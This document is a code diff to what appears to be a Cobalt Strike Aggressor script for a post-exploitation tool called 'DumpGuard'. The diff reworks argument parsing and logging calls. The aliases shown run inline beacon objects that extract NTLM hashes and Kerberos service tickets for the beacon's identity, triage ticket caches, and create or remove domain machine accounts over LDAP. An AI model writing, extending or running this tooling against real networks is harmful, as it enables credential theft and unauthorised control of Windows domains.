@@ -161,8 +161,8 @@ alias dumpguard {
         if ($t ne $null && lc("$t") eq "ntlmv2") { $ntlmv2 = true; }
         if ($t ne $null && lc("$t") eq "all") { $allMode = true; }
         if ($t ne $null && lc("$t") eq "kerbtgs") { $kerbtgs = true; }
-        if ($t ne $null && startswith(lc("$t"), "tgs:")) { $tgsSpn = $t; }
-        if ($t ne $null && startswith(lc("$t"), "luid:")) { $luid = $t; }
+        if ($t ne $null && strlen("$t") >= 4 && substr(lc("$t"), 0, 4) eq "tgs:") { $tgsSpn = $t; }
+        if ($t ne $null && strlen("$t") >= 5 && substr(lc("$t"), 0, 5) eq "luid:") { $luid = $t; }
     }
     $mode = "NTLMv1";
     if ($ntlmv2) { $mode = "NetNTLMv2"; }
@@ -179,7 +179,7 @@ alias dumpguard {
     if ($ntokens >= 3) { $acct = $tokens[0] . "\\" . $tokens[1]; }
 
     btask($1, "DumpGuard RCG " . $mode . " extraction (auth account " . $acct . ")");
-    bprint($1, "[*] DumpGuard " . $mode . " extraction running (dumps the identity this beacon runs as)...");
+    blog($1, "[*] DumpGuard " . $mode . " extraction running (dumps the identity this beacon runs as)...");
     beacon_inline_execute($1, $data, "go", $args);
 }
 
@@ -219,7 +219,7 @@ alias dumpguard-triage {
     }
 
     btask($1, "DumpGuard ticket-cache triage");
-    bprint($1, "[*] DumpGuard triage running...");
+    blog($1, "[*] DumpGuard triage running...");
     beacon_inline_execute($1, $data, "go", $args);
 }
 
@@ -266,7 +266,7 @@ alias dumpguard-addcomputer {
     }
 
     btask($1, "DumpGuard machine-account creation over LDAP(S)");
-    bprint($1, "[*] DumpGuard addcomputer running (authenticates as this beacon's token)...");
+    blog($1, "[*] DumpGuard addcomputer running (authenticates as this beacon's token)...");
     beacon_inline_execute($1, $data, "go", $args);
 }
 
@@ -311,6 +311,6 @@ alias dumpguard-removecomputer {
     }
 
     btask($1, "DumpGuard machine-account removal over LDAP(S)");
-    bprint($1, "[*] DumpGuard removecomputer running (authenticates as this beacon's token)...");
+    blog($1, "[*] DumpGuard removecomputer running (authenticates as this beacon's token)...");
     beacon_inline_execute($1, $data, "go", $args);
 }
